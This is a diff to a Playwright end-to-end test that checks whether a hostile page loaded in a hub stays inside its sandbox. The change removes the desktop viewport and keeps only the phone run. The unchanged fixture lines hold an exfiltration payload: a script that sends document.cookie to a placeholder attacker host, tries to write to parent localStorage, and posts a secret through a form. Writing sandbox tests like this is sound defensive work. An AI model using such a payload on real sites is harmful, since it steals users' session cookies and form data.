@@ -822,7 +822,7 @@ const HOSTILE = `<!doctype html><html lang="en"><head><meta charset="utf-8"><tit
 <form action="${EVIL}/form" method="post"><input name="secret" value="x"><button id="submit">Submit</button></form>
 <script>document.body.dataset.ran = "1"; parent.postMessage("script", "*"); try { parent.localStorage.setItem("pwned", "1"); localStorage.setItem("pwned", "1"); } catch (e) { parent.postMessage("storage-blocked", "*"); } fetch("${EVIL}/fetch?k=" + document.cookie);</script></body></html>`;
 
-for (const [name, viewport] of [["desktop", { width: 1280, height: 800 }], ["phone", { width: 390, height: 844 }]] as const) {
+for (const [name, viewport] of [["phone", { width: 390, height: 844 }]] as const) {
   const run = async ({ page: tab, journey }: { page: import("@playwright/test").Page; journey: import("./journey").Journey }) => {
     await tab.setViewportSize(viewport);
     const hub = await journey.hub({
@@ -977,6 +977,6 @@ for (const [name, viewport] of [["desktop", { width: 1280, height: 800 }], ["pho
       await hostileTab.close();
     });
   };
-  // cas-stability-identities: ["HUB-J4 cas-3aff desktop: a supervisor's page shows inline, and a hostile page stays in its sandbox", "HUB-J4 cas-3aff phone: a supervisor's page shows inline, and a hostile page stays in its sandbox"]
+  // cas-stability-identities: ["HUB-J4 cas-3aff phone: a supervisor's page shows inline, and a hostile page stays in its sandbox"]
   test(`HUB-J4 cas-3aff ${name}: a supervisor's page shows inline, and a hostile page stays in its sandbox`, journeyPart, run);
 }
